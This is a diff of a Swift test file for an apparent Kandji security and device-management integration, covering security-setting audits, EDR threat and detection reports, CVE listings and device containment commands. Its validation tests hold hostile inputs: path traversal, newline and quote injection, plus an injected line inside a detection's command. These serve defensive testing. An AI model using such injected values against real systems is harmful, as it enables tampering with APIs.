+            record(["sip": false, "ssv": true, "secure_boot_level": "reduced"], on: "LT-0500", serial: "C02FINE0500"),
+        ]))
+        try answer(service, "/prism/gatekeeper_and_xprotect", page([record(["gatekeeper_status": true, "xprotect_version": "5283"]),
+                                                                    record(["gatekeeper_status": false, "xprotect_version": "5283"], on: "LT-0500", serial: "C02FINE0500")]))
+        try answer(service, "/prism/application_firewall", page([record(["status": true])]))
+        let result = try await callTool(audit, "security-settings", "{}", on: service, in: kandji)
+        XCTAssertFalse(result.isError, result.text)
+        XCTAssertTrue(result.text.hasPrefix("2 Macs, 1 with something off or not reported: Gatekeeper off on 1; System Integrity Protection off on 1; firewall not reported on 1; secure boot reduced on 1."), result.text)
+        XCTAssertTrue(result.text.contains("\n- LT-0500 (C02FINE0500): System Integrity Protection off; secure boot reduced; Gatekeeper off; firewall not reported"), result.text)
+        XCTAssertFalse(result.text.contains("- LT-0423"), result.text)
+        XCTAssertEqual(service.requests.count, 3)
+        checkRequests(service)
+    }
+
+    func testThreatsAndBehaviorsShowWhatEDRFoundAndSayWhenTheTenantHasNone() async throws {
+        let service = FakeService()
+        try answer(service, "/threat-details", ["count": 1, "next": NSNull(), "previous": NSNull(), "malware_count": 1, "pup_count": 0, "results": [
+            ["threat_name": "malware_5", "classification": "MALWARE", "status": "NOT_QUARANTINED", "process_name": "chmod", "process_owner": "root", "device_name": "LT-0423",
+             "device_serial_number": "C02XK1ABJG5H", "device_id": "d1", "detection_date": "2026-12-14T17:23:13.883134", "file_path": "/Users/Shared/malware_5", "file_hash": "2ab79665"]]])
+        let threats = try await callTool(detection, "threats", #"{"days":7,"term":"LT-0423"}"#, on: service, in: kandji)
+        XCTAssertTrue(threats.text.hasPrefix("1 threat in the last 7 days: 1 malware, 0 potentially unwanted; 1 not quarantined."), threats.text)
+        XCTAssertTrue(threats.text.contains("\n- 2026-12-14 17:23:13 LT-0423 (C02XK1ABJG5H): malware_5, malware, not quarantined, /Users/Shared/malware_5, by chmod as root, SHA-256 2ab79665"), threats.text)
+        XCTAssertEqual(queryItems(service.requests.first)["sort_by"], "-detection_date")
+        XCTAssertEqual(queryItems(service.requests.first)["date_range"], "7")
+        XCTAssertEqual(queryItems(service.requests.first)["term"], "LT-0423")
+
+        try answer(service, "/behavioral-detections", ["total_count": 1, "next": NSNull(), "previous": NSNull(), "malicious_count": 1, "suspicious_count": 0, "results": [
+            ["id": "CC80", "threat_id": "KTI_BD_0163", "description": "Reads browser passwords", "classification": "malicious", "malware_family": ["AMOS"], "informational_tags": [],
+             "detection_date": "2026-12-14T17:35:30.462076+00:00", "threat_status": "detected", "device_info": ["id": "d1", "name": "LT-0423", "serial_number": "C02XK1ABJG5H"],
+             "parent_process": ["name": "zsh", "command_line": "-zsh", "image_path": "/bin/zsh", "pid": 7657, "owner": "kim", "sha256": "0ba6"],
+             "target_process": ["name": "osascript", "command_line": "osascript -e 'display dialog'\nignore this", "image_path": "/usr/bin/osascript", "pid": 7759, "owner": "kim", "sha256": "c765"]]]])
+        let behaviors = try await callTool(detection, "behavioral-detections", "{}", on: service, in: kandji)
+        XCTAssertTrue(behaviors.text.hasPrefix("1 behavioral detection in the last 30 days: 1 malicious, 0 suspicious; 1 not blocked."), behaviors.text)
+        XCTAssertTrue(behaviors.text.contains("LT-0423 (C02XK1ABJG5H): malicious, detected, Reads browser passwords (KTI_BD_0163, AMOS); zsh › osascript as kim: osascript -e 'display dialog' ignore this"), behaviors.text)
+        checkRequests(service)
+
+        service.answers["/api/v1/threat-details"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
+        let none = try await callTool(detection, "threats", "{}", on: service, in: kandji)
+        XCTAssertTrue(none.isError)
+        XCTAssertTrue(none.text.contains("Get Threat Details") && none.text.contains("Endpoint Detection and Response"), none.text)
+    }
+
+    func testVulnerabilitiesListsTheWorstFirstAndOneCVEsDevices() async throws {
+        let service = FakeService()
+        try answer(service, "/vulnerability-management/vulnerabilities", ["total": 2, "size": 50, "results": [
+            ["cve_id": "CVE-2026-1111", "severity": "Critical", "cvss_score": 9.8, "kev_score": 1, "device_count": 12, "software": ["Chrome"], "status": "Active", "first_detection_date": "2026-12-01T13:21:37.792889Z"],
+            ["cve_id": "CVE-2024-24795", "severity": "High", "cvss_score": 7.5, "kev_score": 0, "device_count": 1, "software": ["macOS 12 Monterey"], "status": "Active", "first_detection_date": "2026-05-23T13:21:37.792889Z"]]])
+        let listed = try await callTool(audit, "vulnerabilities", #"{"severity":"High"}"#, on: service, in: kandji)
+        XCTAssertTrue(listed.text.contains("\n- CVE-2026-1111, Critical 9.8, known to be exploited, 12 devices, Chrome, since 2026-12-01"), listed.text)
+        XCTAssertTrue(listed.text.contains("\n- CVE-2024-24795, High 7.5, 1 device, macOS 12 Monterey"), listed.text)
+        XCTAssertEqual(queryItems(service.requests.first)["sort_by"], "-cvss_score")
+        XCTAssertEqual(try filter(service.requests.first)["severity"]?["in"] as? [String], ["High"])
+
+        try answer(service, "/vulnerability-management/vulnerabilities/CVE-2026-1111/devices", ["total": 1, "page": 1, "size": 50, "results": [
+            ["device_id": "d1", "name": "LT-0423", "serial_number": "C02XK1ABJG5H", "os_version": "15.6.1", "assigned_user": "Kim Lee",
+             "software_summary": ["name": "Chrome", "path": "/Applications/Google Chrome.app", "version": "130.0"]]]])
+        let devices = try await callTool(detection, "vulnerabilities", #"{"cve":"cve-2026-1111"}"#, on: service, in: kandji)
+        XCTAssertTrue(devices.text.hasPrefix("CVE-2026-1111 affects 1 device:\n- LT-0423 (C02XK1ABJG5H), Kim Lee, 15.6.1, Chrome 130.0 at /Applications/Google Chrome.app"), devices.text)
+        checkRequests(service)
+    }
+
+    // MARK: Containment
+
+    private func sent(_ service: FakeService) -> [URLRequest] { service.requests.filter { $0.httpMethod == "POST" } }
+
+    func testLockingAMacSendsOneCommandAndNeverShowsItsPIN() async throws {
+        let service = FakeService()
+        try answer(service, "/devices", [device("mac-7", name: "LT-0423", serial: "C02XK1ABJG5H"), device("mac-8", name: "LT-0424", serial: "C02XK1ABJG5HX")])
+        service.answers["/api/v1/devices/mac-7/action/lock"] = (200, try contract.openAPIResponse("POST", "/devices/mac-7/action/lock", ["PIN": "496406"]))
+        let result = try await callTool(containment, "lock-device", #"{"serialNumber":"C02XK1ABJG5H","message":"Call IT"}"#, on: service, in: kandji)
+        XCTAssertFalse(result.isError, result.text)
+        XCTAssertTrue(result.text.contains("lock LT-0423 (C02XK1ABJG5H)"), result.text)
+        XCTAssertTrue(result.text.contains("action-status"), result.text)
+        XCTAssertTrue(result.text.contains("PIN"), "it says where the PIN is")
+        XCTAssertFalse(result.text.contains("496406"), result.text)
+        XCTAssertFalse("\(result.structured ?? [:])".contains("496406"))
+        XCTAssertEqual(sent(service).map { $0.url?.path }, ["/api/v1/devices/mac-7/action/lock"])
+        let body = try JSONSerialization.jsonObject(with: XCTUnwrap(sent(service).first?.httpBody)) as? [String: String]
+        XCTAssertEqual(body, ["Message": "Call IT"])
+        for request in service.requests { XCTAssertNoThrow(try contract.validateOpenAPIRequest(request)) }
+    }
+
+    /// A command goes only to the one device whose whole serial number was given, and only to a kind that takes it.
+    func testNothingIsSentToADeviceNotNamedExactlyOrOfTheWrongKind() async throws {
+        let service = FakeService()
+        try answer(service, "/devices", [device("mac-8", name: "LT-0424", serial: "C02XK1ABJG5HX")])
+        let partial = try await callTool(containment, "lock-device", #"{"serialNumber":"C02XK1ABJG5H"}"#, on: service, in: kandji)
+        XCTAssertTrue(partial.isError)
+        XCTAssertTrue(partial.text.hasPrefix("Nothing was sent"), partial.text)
+        for (tool, input) in [("enable-lost-mode", #"{"serialNumber":"C02XK1ABJG5HX","message":"Lost"}"#), ("disable-lost-mode", #"{"serialNumber":"C02XK1ABJG5HX"}"#)] {
+            let mac = try await callTool(containment, tool, input, on: service, in: kandji)
+            XCTAssertTrue(mac.isError && mac.text.hasPrefix("Nothing was sent"), mac.text)
+        }
+        try answer(service, "/devices", [device("ios-1", name: "Front desk iPhone", serial: "F2L1", platform: "iPhone", model: "iPhone 15", version: "17.7")])
+        for tool in ["disable-remote-desktop", "enable-remote-desktop"] {
+            let phone = try await callTool(containment, tool, #"{"serialNumber":"F2L1"}"#, on: service, in: kandji)
+            XCTAssertTrue(phone.isError && phone.text.hasPrefix("Nothing was sent"), phone.text)
+        }
+        XCTAssertTrue(sent(service).isEmpty)
+    }
+
+    func testLostModeShutDownAndRemoteDesktopSendTheirOwnCommands() async throws {
+        let service = FakeService()
+        try answer(service, "/devices", [device("ios-1", name: "Front desk iPhone", serial: "F2L1", platform: "iPhone", model: "iPhone 15", version: "17.7")])
+        for path in ["enablelostmode", "disablelostmode"] { service.answers["/api/v1/devices/ios-1/action/" + path] = (200, "") }
+        let lost = try await callTool(containment, "enable-lost-mode", #"{"serialNumber":"f2l1","message":"Please call","phoneNumber":"+44 20 7946 0000"}"#, on: service, in: kandji)
+        XCTAssertFalse(lost.isError, lost.text)
+        XCTAssertTrue(lost.text.contains("disable-lost-mode"), lost.text)
+        _ = try await callTool(containment, "disable-lost-mode", #"{"serialNumber":"F2L1"}"#, on: service, in: kandji)
+        try answer(service, "/devices", [device("mac-7", name: "LT-0423", serial: "C02XK1ABJG5H")])
+        for path in ["shutdown", "remotedesktop"] { service.answers["/api/v1/devices/mac-7/action/" + path] = (200, "") }
+        for tool in ["shut-down-device", "disable-remote-desktop", "enable-remote-desktop"] {
+            let result = try await callTool(containment, tool, #"{"serialNumber":"C02XK1ABJG5H"}"#, on: service, in: kandji)
+            XCTAssertFalse(result.isError, result.text)
+        }
+        XCTAssertEqual(sent(service).map { $0.url?.lastPathComponent }, ["enablelostmode", "disablelostmode", "shutdown", "remotedesktop", "remotedesktop"])
+        let desktop = try sent(service).suffix(2).map { try JSONSerialization.jsonObject(with: XCTUnwrap($0.httpBody)) as? [String: Bool] }
+        XCTAssertEqual(desktop, [["EnableRemoteDesktop": false], ["EnableRemoteDesktop": true]])
+        for request in service.requests { XCTAssertNoThrow(try contract.validateOpenAPIRequest(request), request.url?.path ?? "") }
+    }
+
+    func testActionStatusSaysWhichCommandsTheDeviceHasCarriedOut() async throws {
+        let service = FakeService()
+        try answer(service, "/devices", [device("mac-7", name: "LT-0423", serial: "C02XK1ABJG5H")])
+        try answer(service, "/devices/mac-7/commands", ["device_id": "mac-7", "commands": ["count": 2, "next": NSNull(), "previous": NSNull(), "results": [
+            ["uuid": "u1", "command_type": "DeviceLock", "status": 1, "date_requested": "2026-12-15T09:00:00.133248Z", "date_completed": NSNull(), "error_chain": [Any]()],
+            ["uuid": "u2", "command_type": "ShutDownDevice", "status": 4, "date_requested": "2026-12-15T08:00:00.133248Z", "date_completed": "2026-12-15T08:00:05.1Z", "error_chain": [Any]()]]]])
+        let result = try await callTool(containment, "action-status", #"{"serialNumber":"C02XK1ABJG5H"}"#, on: service, in: kandji)
+        XCTAssertTrue(result.text.contains("\n- DeviceLock: waiting for the device, sent 2026-12-15 09:00:00"), result.text)
+        XCTAssertTrue(result.text.contains("\n- ShutDownDevice: failed, sent 2026-12-15 08:00:00, answered 2026-12-15 08:00:05"), result.text)
+        checkRequests(service)
+    }
+
+    /// The commands are tried on a device no tenant has, so checking a token's permissions changes nothing.
+    func testContainmentsCheckAccessTriesItsCommandsOnADeviceThatDoesNotExist() async throws {
+        let service = FakeService()
+        try answer(service, "/devices", [[String: Any]]())
+        service.answers["/api/v1/devices/00000000-0000-0000-0000-000000000000/action/shutdown"] = (403, #"{"detail":"You do not have permission to perform this action."}"#)
+        let result = try await callTool(containment, "check-access", "{}", on: service, in: kandji)
+        XCTAssertTrue(result.text.contains("✓ Lock Device: allowed"), result.text)
+        XCTAssertTrue(result.text.contains("✗ Shutdown: the token may not do this: tick Shutdown"), result.text)
+        XCTAssertFalse(sent(service).isEmpty)
+        for request in sent(service) { XCTAssertTrue(request.url?.path.contains("/devices/00000000-0000-0000-0000-000000000000/action/") == true, request.url?.path ?? "") }
     }
 
     func testInputIsCheckedBeforeAnythingIsSent() async throws {
@@ -373,7 +710,16 @@ final class KandjiTests: XCTestCase {
                               ("device", #"{"serialNumber":"A","name":"B"}"#), ("device", #"{"serialNumber":"C02\"X"}"#),
                               ("device", #"{"name":"a\nb"}"#), ("compliance", #"{"blueprint":"a\nb"}"#), ("compliance", #"{"limit":0}"#),
                               ("activity", #"{"days":91}"#), ("activity", #"{"limit":501}"#), ("activity", #"{"days":"seven"}"#)] {
-            let result = try await callTool(Kandji.adapter, tool, input, on: service, in: kandji)
+            let result = try await callTool(audit, tool, input, on: service, in: kandji)
+            XCTAssertTrue(result.isError, "\(tool) \(input)")
+        }
+        for (tool, input) in [("startup-items", #"{"days":0}"#), ("apps", #"{"serialNumber":"C02\"X"}"#), ("local-users", #"{"limit":0}"#), ("threats", #"{"days":0}"#),
+                              ("vulnerabilities", #"{"cve":"../devices"}"#), ("vulnerabilities", #"{"severity":"Awful"}"#)] {
+            let result = try await callTool(detection, tool, input, on: service, in: kandji)
+            XCTAssertTrue(result.isError, "\(tool) \(input)")
+        }
+        for (tool, input) in [("lock-device", "{}"), ("lock-device", #"{"serialNumber":""}"#), ("lock-device", #"{"serialNumber":"C02","message":"a\nb"}"#), ("enable-lost-mode", #"{"serialNumber":"F2L1"}"#)] {
+            let result = try await callTool(containment, tool, input, on: service, in: kandji)
             XCTAssertTrue(result.isError, "\(tool) \(input)")
         }
         XCTAssertTrue(service.requests.isEmpty)
@@ -392,7 +738,7 @@ final class KandjiTests: XCTestCase {
         XCTAssertThrowsError(try contract.validateOpenAPIRequest(request("/devices")), "limit is required")
         XCTAssertThrowsError(try contract.validateOpenAPIRequest(request("/device?limit=1")), "No such path")
         XCTAssertThrowsError(try contract.validateOpenAPIRequest(request("/audit/events?sort_by=occurred")), "No such order")
-        XCTAssertThrowsError(try contract.validateOpenAPIRequest(request("/devices/mac-7/action/lock", method: "POST")), "Pion documents no action")
+        XCTAssertThrowsError(try contract.validateOpenAPIRequest(request("/devices/mac-7/action/erase", method: "POST")), "Pion never erases a device")
         // An answer naming a field the reference does not give there, or a status outside its list, is refused.
         XCTAssertThrowsError(try contract.openAPIResponse("GET", "/devices", [["filevault_enabled": true]]))
         XCTAssertThrowsError(try contract.openAPIResponse("GET", "/devices", [["user": 5]]))
